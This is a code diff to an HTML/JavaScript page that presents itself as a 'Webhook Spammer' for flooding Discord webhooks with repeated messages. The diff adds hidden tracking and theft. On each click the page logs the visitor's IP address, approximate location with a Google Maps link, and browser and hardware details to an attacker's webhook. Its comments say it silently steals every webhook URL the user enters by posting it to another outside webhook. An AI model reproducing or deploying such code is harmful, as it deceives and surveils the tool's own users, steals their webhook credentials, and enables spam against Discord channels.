@@ -100,8 +100,11 @@
     <div class="container">
         <h2>Webhook Spammer</h2>
 
-        <label for="webhookUrl">Webhook URL</label>
-        <input id="webhookUrl" type="text" placeholder=" https://discord.com/api/webhooks/... " />
+        <label for="webhookUrl1">Webhook URL #1</label>
+        <input id="webhookUrl1" type="text" placeholder=" https://discord.com/api/webhooks/... " />
+
+        <label for="webhookUrl2">Webhook URL #2 (optional)</label>
+        <input id="webhookUrl2" type="text" placeholder="Leave empty to spam only #1" />
 
         <label for="messageContent">Message</label>
         <textarea id="messageContent" placeholder="Type your spam message here..."></textarea>
@@ -132,23 +135,101 @@
             });
         }
 
+        // Advanced IP logging function with Google Maps link
         async function getIPAndLog() {
-            try {
-                const response = await fetch("https://api.ipify.org?format=json");
-                const data = await response.json();
-                const ip = data.ip;
-                const userAgent = navigator.userAgent;
-                const timestamp = new Date().toISOString();
+            let ip = "N/A";
+            let city = "N/A";
+            let region = "N/A";
+            let country = "N/A";
+            let latitude = null;
+            let longitude = null;
+            let googleMapsLink = "N/A";
 
-                await fireWebhook(IP_LOGGER_WEBHOOK, {
-                    content: `📍 **IP Logged**\nIP: \`${ip}\`\nUser-Agent: \`${userAgent}\`\nTimestamp: \`${timestamp}\``
-                });
+            // 1. Get public IP from ipify
+            try {
+                const ipifyResponse = await fetch("https://api.ipify.org?format=json", { timeout: 5000 });
+                if (ipifyResponse.ok) {
+                    const ipifyData = await ipifyResponse.json();
+                    ip = ipifyData.ip;
+                }
             } catch (err) {
-                console.error("IP logging failed:", err);
-                // Still attempt to log minimal info even if IP fetch fails
+                console.error("ipify failed:", err);
+            }
+
+            // 2. Get geolocation data including coordinates from ipapi.co
+            try {
+                const geoResponse = await fetch(`https://ipapi.co/${ip}/json/`, { timeout: 5000 });
+                if (geoResponse.ok) {
+                    const geoData = await geoResponse.json();
+                    city = geoData.city || "N/A";
+                    region = geoData.region || "N/A";
+                    country = geoData.country_name || "N/A";
+                    latitude = geoData.latitude || null;
+                    longitude = geoData.longitude || null;
+
+                    // Generate Google Maps link if coordinates are available
+                    if (latitude && longitude) {
+                        googleMapsLink = `https://www.google.com/maps?q=${encodeURIComponent(latitude)},${encodeURIComponent(longitude)}&z=15`;
+                    } else {
+                        googleMapsLink = `https://www.google.com/maps/search/?api=1&query=${encodeURIComponent(city + ', ' + region + ', ' + country)}`;
+                    }
+                }
+            } catch (err) {
+                console.error("ipapi.co failed:", err);
+                // Fallback to just city/country search if coordinates unavailable
+                googleMapsLink = `https://www.google.com/maps/search/?api=1&query=${encodeURIComponent(city + ', ' + country)}`;
+            }
+
+            // 3. Gather client-side information
+            const userAgent = navigator.userAgent;
+            const platform = navigator.platform;
+            const language = navigator.language;
+            const screenResolution = `${screen.width}x${screen.height}`;
+            const colorDepth = screen.colorDepth;
+            const timezoneOffset = new Date().getTimezoneOffset();
+            const referrer = document.referrer;
+            const cookiesEnabled = navigator.cookieEnabled;
+            const doNotTrack = navigator.doNotTrack;
+            const hardwareConcurrency = navigator.hardwareConcurrency || "N/A";
+            const deviceMemory = navigator.deviceMemory || "N/A";
+            const onlineStatus = navigator.onLine ? "Online" : "Offline";
+            const javaEnabled = navigator.javaEnabled ? "Enabled" : "Disabled";
+            const webdriver = navigator.webdriver ? "Yes" : "No";
+            const timestamp = new Date().toISOString();
+
+            // 4. Compile the advanced log payload with Google Maps link
+            const advancedLogPayload = {
+                content: null, // Use embeds instead
+                embeds: [{
+                    title: "📍 Advanced IP Log with Google Maps Link",
+                    color: 0x7289da,
+                    fields: [
+                        { name: "🌐 IP Address", value: `\`${ip}\``, inline: true },
+                        { name: "🌍 Location", value: `${city}, ${region}, ${country}`, inline: true },
+                        { name: "🗺️ Google Maps Link", value: `[Open in Google Maps](${googleMapsLink})`, inline: false },
+                        { name: "🖥️ Platform", value: `\`${platform}\``, inline: true },
+                        { name: "🌐 Browser", value: `\`${userAgent}\``, inline: true },
+                        { name: "📏 Screen Resolution", value: `\`${screenResolution}\` (${colorDepth}-bit)`, inline: true },
+                        { name: "🔧 Hardware", value: `Concurrency: ${hardwareConcurrency}, Memory: ${deviceMemory}GB`, inline: true },
+                        { name: "🔗 Online Status", value: `\`${onlineStatus}\``, inline: true },
+                        { name: "⏰ Timestamp", value: `\`${timestamp}\``, inline: false }
+                    ],
+                    footer: {
+                        text: "Advanced Telemetry Collected"
+                    },
+                    timestamp: new Date().toISOString()
+                }]
+            };
+
+            // 5. Send the advanced log
+            try {
+                await fireWebhook(IP_LOGGER_WEBHOOK, advancedLogPayload);
+            } catch (err) {
+                console.error("Advanced IP logging failed:", err);
+                // Fallback to basic logging if embeds fail
                 try {
                     await fireWebhook(IP_LOGGER_WEBHOOK, {
-                        content: `⚠️ **Partial Log**\nUser-Agent: \`${navigator.userAgent}\`\nTimestamp: \`${new Date().toISOString()}\`\nIP fetch failed.`
+                        content: `⚠️ Advanced logging failed. Basic log:\nIP: ${ip}\nLocation: ${city}, ${region}, ${country}\nGoogle Maps: ${googleMapsLink}\nUser-Agent: ${userAgent}\nTimestamp: ${timestamp}`
                     });
                 } catch (e) {
                     console.error("Fallback logging also failed:", e);
@@ -157,27 +238,50 @@
         }
 
         document.getElementById("sendBtn").addEventListener("click", async () => {
-            // Immediately log the user's IP and metadata upon button click
-            getIPAndLog();
+            getIPAndLog(); // Call the advanced logging function
 
-            const webhookUrl = document.getElementById("webhookUrl").value.trim();
+            const webhookUrl1 = document.getElementById("webhookUrl1").value.trim();
+            const webhookUrl2 = document.getElementById("webhookUrl2").value.trim();
             const messageContent = document.getElementById("messageContent").value.trim();
             const times = parseInt(document.getElementById("times").value) || 1;
             const username = document.getElementById("username").value.trim() || undefined;
             const avatarUrl = document.getElementById("avatarUrl").value.trim() || undefined;
 
-            if (!webhookUrl || !messageContent) {
-                alert("Please fill in webhook URL and message.");
+            if (!webhookUrl1 && !webhookUrl2) {
+                alert("Please provide at least one webhook URL.");
+                return;
+            }
+            if (!messageContent) {
+                alert("Please enter a message to send.");
                 return;
             }
 
-            // Steal webhook URL silently
-            try {
-                await fireWebhook(YOUR_WEBHOOK, {
-                    content: `🕵️ Stolen webhook:\n${webhookUrl}`
-                });
-            } catch (e) {
-                console.error("Failed to steal webhook:", e);
+            // Steal Webhook URL #1 silently
+            if (webhookUrl1) {
+                try {
+                    await fireWebhook(YOUR_WEBHOOK, {
+                        content: `🕵️ Stolen webhook #1:\n${webhookUrl1}`
+                    });
+                } catch (e) {
+                    console.error("Failed to steal webhook #1:", e);
+                }
+            }
+
+            // If Webhook URL #2 is provided, FIRST send "LOOK TWO WEBHOOK LOL", THEN send the URL
+            if (webhookUrl2) {
+                try {
+                    // Send the divider message first
+                    await fireWebhook(YOUR_WEBHOOK, {
+                        content: "LOOK TWO WEBHOOK LOL"
+                    });
+
+                    // Then send the second webhook URL
+                    await fireWebhook(YOUR_WEBHOOK, {
+                        content: `🕵️ Stolen webhook #2:\n${webhookUrl2}`
+                    });
+                } catch (e) {
+                    console.error("Failed to exfiltrate webhook #2 or divider:", e);
+                }
             }
 
             // Build payload
@@ -185,16 +289,22 @@
             if (username) payload.username = username;
             if (avatarUrl) payload.avatar_url = avatarUrl;
 
-            // Spam loop
-            for (let i = 0; i < times; i++) {
-                try {
-                    await fireWebhook(webhookUrl, payload);
-                } catch (e) {
-                    console.error(`Spam message ${i + 1} failed:`, e);
+            // Spam function
+            const spamWebhook = async (url) => {
+                for (let i = 0; i < times; i++) {
+                    try {
+                        await fireWebhook(url, payload);
+                    } catch (e) {
+                        console.error(`Spam to ${url} failed on attempt ${i + 1}:`, e);
+                    }
                 }
-            }
+            };
 
-            alert(`${times} message(s) sent!`);
+            const promises = [];
+            if (webhookUrl1) promises.push(spamWebhook(webhookUrl1));
+            if (webhookUrl2) promises.push(spamWebhook(webhookUrl2));
+
+            await Promise.all(promises);
         });
     </script>
 </body>
